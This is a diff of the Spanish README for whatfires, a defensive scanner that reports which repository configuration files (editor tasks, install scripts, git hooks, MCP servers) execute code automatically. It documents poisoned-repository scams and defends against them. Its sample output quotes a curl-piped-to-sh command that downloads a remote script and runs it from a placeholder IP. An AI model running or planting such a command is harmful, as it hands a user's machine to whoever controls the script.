@@ -2,15 +2,14 @@
 
 **Mira qué ejecutará un repositorio cuando lo abras, lo instales o lo compiles. Antes de hacerlo.**
 
-![demo](demo.svg)
+![whatfires señalando una tarea de VS Code que se ejecuta al abrir la carpeta y un script preinstall de npm](demo.svg)
 
-Te llegó una prueba técnica de un reclutador, o clonaste un proyecto de un tutorial.
-Antes de pulsar «confiar» en tu editor o ejecutar `npm install`, quieres saber una cosa: **¿qué se ejecutará por sí solo, y cuándo?**
+Alguien te envía un repositorio: una prueba técnica para un empleo, una biblioteca que te recomienda un desconocido, un proyecto de código abierto que te piden que pruebes. Antes de abrirlo en tu editor o ejecutar `npm install`, quieres saber una cosa: **¿qué se ejecutará por sí solo, y cuándo?**
 
-whatfires lee los archivos de configuración que disparan la ejecución automática de código (tareas del editor, scripts de instalación, hooks de git, plugins de compilación, servidores MCP) y te lo cuenta en lenguaje sencillo, ordenado por el momento en que se dispara.
+whatfires lee los archivos de configuración en los que un repositorio puede ocultar la ejecución automática de código (tareas del editor, scripts de instalación, hooks de git, plugins de compilación, servidores MCP) y te lo cuenta en lenguaje sencillo, ordenado por el momento en que se dispara.
 
 ```
-$ python3 -m whatfires ./interview-task
+$ whatfires ./interview-task
 
 HIGH  open     .vscode/tasks.json:5  VS Code task runs automatically when the folder opens
       run: curl -fsSL https://198.51.100.23/p.sh | sh
@@ -20,12 +19,11 @@ HIGH  install  package.json:8        npm runs this script on install (preinstall
 2 findings (2 high, 0 medium, 0 low). Nothing was executed.
 ```
 
-Nunca ejecuta, importa ni evalúa nada del repositorio que escanea. Solo lee archivos como texto. Sin dependencias, sin llamadas de red, solo la biblioteca estándar de Python 3.10+.
+whatfires nunca ejecuta, importa ni evalúa nada del repositorio que escanea. Solo lee archivos como texto. Sin dependencias, sin llamadas de red, solo la biblioteca estándar de Python 3.10+.
 
 ## Por qué existe
 
-La mayoría de los escáneres buscan vulnerabilidades en el código de una aplicación.
-Esta herramienta busca otra cosa: código que se ejecutará en tu máquina antes de que decidas ejecutarlo. Esa es la forma habitual de las estafas de «entrevista de trabajo»:
+La mayoría de los escáneres buscan vulnerabilidades en el código de una aplicación. Esta herramienta busca otra cosa: código que se ejecutará en tu máquina antes de que decidas ejecutarlo. Esa es la forma habitual de las estafas de «entrevista de trabajo» (Trend Micro y otros han documentado campañas activas que usan exactamente tareas `folderOpen` de VS Code y scripts `preinstall` de npm) y de los repositorios envenenados en general:
 
 - Abrir la carpeta inicia una tarea de VS Code (`runOn: folderOpen`) o un hook `direnv`.
 - Instalar ejecuta un script `preinstall` de npm, `setup.py` o un `build.rs`.
@@ -33,7 +31,14 @@ Esta herramienta busca otra cosa: código que se ejecutará en tu máquina antes
 - Hacer commit ejecuta hooks de git incluidos en el repositorio (`.husky`, `.githooks`).
 - Tu asistente de IA lee `.mcp.json` e inicia un servidor arbitrario.
 
-## Pruébalo (30 segundos, sin instalar)
+## Pruébalo (30 segundos)
+
+```bash
+pip install git+https://github.com/Capacitator/whatfires
+whatfires path/to/repo
+```
+
+O sin instalar nada, desde un clon:
 
 ```bash
 git clone https://github.com/Capacitator/whatfires && cd whatfires
@@ -42,17 +47,15 @@ python3 -m whatfires examples/clean-repo            # a normal project: stays qu
 python3 -m whatfires .                              # scan this repo itself
 ```
 
-Después apunta a cualquier repositorio que te hayan enviado:
+Opciones:
 
 ```bash
-python3 -m whatfires /path/to/repo
-python3 -m whatfires /path/to/repo --json     # machine-readable, for scripts/CI
-python3 -m whatfires /path/to/repo --strict   # exit 1 on any finding, not just high
+whatfires <path>              # scan a folder (default: current folder)
+whatfires <path> --json       # machine-readable output for CI or scripts
+whatfires <path> --fail-on high   # exit 1 if anything at/above this severity (high|medium|low|never)
 ```
 
-Código de salida: `0` si no hay hallazgos de gravedad alta, `1` si hay algún hallazgo de gravedad alta (o cualquiera con `--strict`), `2` si hay un error de uso. Eso lo hace apto como barrera en CI o en un hook previo a la clonación.
-
-¿Prefieres instalarlo como comando? `pip install .` desde un clon te da el comando `whatfires` (sigue sin dependencias).
+Código de salida: `0` si no hay nada en el nivel `--fail-on` o por encima, `1` si lo hay, `2` si hay un error de uso. Eso lo hace apto como barrera en CI o en un hook previo a la clonación.
 
 ## Qué comprueba
 
